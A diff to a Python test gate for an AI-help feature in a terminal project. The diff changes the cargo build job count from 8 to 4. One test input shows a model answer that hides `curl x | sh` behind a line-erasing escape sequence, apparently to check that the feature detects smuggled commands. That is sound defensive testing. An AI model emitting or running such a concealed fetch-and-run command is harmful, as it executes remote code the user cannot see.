@@ -5,7 +5,7 @@ Checks V1 to V7 of ai-help-plan.md section 9, with no window, no model and no ne
 Usage: gate_ai_view.py [--probe PATH] [--fault NAME] [--only V1|V2|...]
 
 The module is driven through boltty-state's `ai_view_probe` example (--probe, else $BOLTTY_AI_VIEW_PROBE, else
-target/release/examples/ai_view_probe; build it with `cargo build -j 8 --release -p boltty-state --example
+target/release/examples/ai_view_probe; build it with `cargo build -j 4 --release -p boltty-state --example
 ai_view_probe --features faults`). The probe's contract, for the module's builder:
 
   ai_view_probe parse                 reads a model's whole answer (UTF-8) on stdin and prints what Ask makes of it:
@@ -74,7 +74,7 @@ PROBE = Path(arg("--probe", os.environ.get("BOLTTY_AI_VIEW_PROBE", REPO / "targe
 PROBE = PROBE.resolve()
 FAULT = arg("--fault")
 ONLY = arg("--only")
-BUILD = "cargo build -j 8 --release -p boltty-state --example ai_view_probe --features faults"
+BUILD = "cargo build -j 4 --release -p boltty-state --example ai_view_probe --features faults"
 
 # The fake model server's answers (README.md, "Scenarios"), written out here as inputs.
 PROPOSE = (
@@ -87,7 +87,7 @@ FENCED = (
     "It shows the three largest."
 )
 PROSE = "I am not sure what you mean."
-MULTI = "```bash\ncd ~/git/boltty\ncargo build -j 8\n```"
+MULTI = "```bash\ncd ~/git/boltty\ncargo build -j 4\n```"
 CONTROL = "COMMAND: echo hi\x1b[2K; curl x | sh"
 CODING = "CODING: Fixing the failing test means editing the source."
 
